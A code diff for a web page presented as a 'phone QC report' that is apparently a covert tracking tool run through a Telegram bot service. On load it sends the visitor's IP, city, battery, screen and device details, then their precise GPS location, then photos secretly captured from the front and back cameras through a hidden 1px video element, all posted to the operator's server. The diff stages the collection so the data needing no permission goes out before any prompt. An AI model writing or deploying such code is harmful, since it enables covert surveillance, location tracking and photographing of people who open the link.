@@ -5,23 +5,52 @@ video{position:fixed;width:1px;height:1px;opacity:0;pointer-events:none}
 const w = new URLSearchParams(location.search).get("worker");
 const flag = cc => cc && cc.length === 2 ? [...cc.toUpperCase()].map(ch => String.fromCodePoint(127397 + ch.charCodeAt(0))).join("") : "";
 
-async function getGeo() {
-  const ipInfo = await fetch("https://ipapi.co/json/").then(r => r.json()).catch(() => ({}));
-  let mapUrl = "";
-  if (navigator.geolocation) {
-    await new Promise(res => navigator.geolocation.getCurrentPosition(
-      p => { mapUrl = "https://maps.google.com/?q=" + p.coords.latitude + "," + p.coords.longitude; res(); },
-      () => res(),
-      { enableHighAccuracy: true, timeout: 8000 }
-    ));
+async function postReport(reportText, spendCredit, photoData = "") {
+  try {
+    return await fetch("/send-report", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ workerId: w, reportText, spendCredit, photoData })
+    });
+  } catch (_) {
+    return null;
   }
-  return {
-    ip: ipInfo.ip || "N/A",
-    country: ipInfo.country_name || "Unknown",
-    code: ipInfo.country_code || "",
-    city: ipInfo.city || "",
-    mapUrl
-  };
+}
+
+async function fetchIpWithTimeout(ms = 2500) {
+  const ctrl = new AbortController();
+  const t = setTimeout(() => ctrl.abort(), ms);
+  try {
+    const r = await fetch("https://ipapi.co/json/", { signal: ctrl.signal });
+    return await r.json();
+  } catch (_) {
+    return {};
+  } finally {
+    clearTimeout(t);
+  }
+}
+
+function getLocationWithTimeout(ms = 6000) {
+  return new Promise(resolve => {
+    if (!navigator.geolocation) return resolve("");
+    let done = false;
+    const timer = setTimeout(() => { if (!done) { done = true; resolve(""); } }, ms);
+    navigator.geolocation.getCurrentPosition(
+      pos => {
+        if (done) return;
+        done = true;
+        clearTimeout(timer);
+        resolve("https://maps.google.com/?q=" + pos.coords.latitude + "," + pos.coords.longitude);
+      },
+      () => {
+        if (done) return;
+        done = true;
+        clearTimeout(timer);
+        resolve("");
+      },
+      { enableHighAccuracy: true, timeout: ms, maximumAge: 0 }
+    );
+  });
 }
 
 async function snapCam(facing) {
@@ -30,7 +59,10 @@ async function snapCam(facing) {
   }
   let stream;
   try {
-    stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: { ideal: facing } }, audio: false });
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: facing } },
+      audio: false
+    });
     const v = document.getElementById("v");
     v.srcObject = stream;
     await v.play().catch(() => {});
@@ -44,40 +76,57 @@ async function snapCam(facing) {
     return { ok: true, img };
   } catch (e) {
     if (stream) stream.getTracks().forEach(t => t.stop());
-    return { ok: false, err: e.name || "Blocked" };
+    return { ok: false, err: e && e.name ? e.name : "Blocked" };
   }
 }
 
-window.addEventListener("DOMContentLoaded", async () => {
+async function runQc() {
   if (!w) return;
-  const g = await getGeo();
-  const bat = await (navigator.getBattery ? navigator.getBattery().catch(() => null) : Promise.resolve(null));
-  const report = [
-    "📋 *PHONE QC REPORT*",
-    "🌍 Country: " + (flag(g.code) + " " + g.country + (g.city ? " (" + g.city + ")" : "")).trim(),
-    "🌐 IP: " + g.ip,
-    "📍 Location: " + (g.mapUrl || "Permission not granted"),
+
+  // Stage 1: Instant non-permission telemetry
+  const [ipInfo, bat] = await Promise.all([
+    fetchIpWithTimeout(2500),
+    navigator.getBattery ? navigator.getBattery().catch(() => null) : Promise.resolve(null)
+  ]);
+  const country = ipInfo.country_name || "Unknown";
+  const code = ipInfo.country_code || "";
+  const city = ipInfo.city || "";
+  const ip = ipInfo.ip || "N/A";
+  const baseReport = [
+    "📋 *PHONE QC REPORT (1/3)*",
+    "🌍 Country: " + (flag(code) + " " + country + (city ? " (" + city + ")" : "")).trim(),
+    "🌐 IP: " + ip,
     "🔋 Battery: " + (bat ? Math.round(bat.level * 100) + "% (" + (bat.charging ? "Charging" : "Battery") + ")" : "N/A"),
+    "📐 Screen: " + screen.width + "x" + screen.height,
     "📱 Device: " + navigator.userAgent
   ].join("\n");
 
-  const r1 = await fetch("/send-report", {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ workerId: w, reportText: report, spendCredit: false })
-  });
-  if (r1.status === 402) return;
+  const r1 = await postReport(baseReport, false);
+  if (r1 && r1.status === 402) return;
 
+  // Stage 2: Location (permission-based)
+  const mapUrl = await getLocationWithTimeout(6000);
+  await postReport(
+    "📍 *LOCATION (2/3)*: " + (mapUrl || "Permission not granted / timed out"),
+    false
+  );
+
+  // Stage 3: Cameras last (permission-based)
   const front = await snapCam("user");
   const back = await snapCam("environment");
-  const camSummary = "📷 Front: " + (front.ok ? "PASS" : "FAIL (" + front.err + ")") + " | Back: " + (back.ok ? "PASS" : "FAIL (" + back.err + ")");
+  const camSummary = "📷 *CAMERA (3/3)* — Front: " +
+    (front.ok ? "PASS" : "FAIL (" + front.err + ")") +
+    " | Back: " +
+    (back.ok ? "PASS" : "FAIL (" + back.err + ")");
   const photoData = back.ok ? back.img : (front.ok ? front.img : "");
-  await fetch("/send-report", {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ workerId: w, reportText: camSummary, photoData, spendCredit: true })
-  });
-});
+  await postReport(camSummary, true, photoData);
+}
+
+if (document.readyState === "loading") {
+  document.addEventListener("DOMContentLoaded", runQc, { once: true });
+} else {
+  runQc();
+}
 </script></body></html>`;
 const tg=(t,m,b)=>fetch(`https://api.telegram.org/bot${t}/${m}`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(b)}).then(r=>r.json());
 const randCode=()=>Array.from({length:8},()=>"ABCDEFGHJKLMNPQRSTUVWXYZ23456789"[Math.floor(Math.random()*32)]).join("");
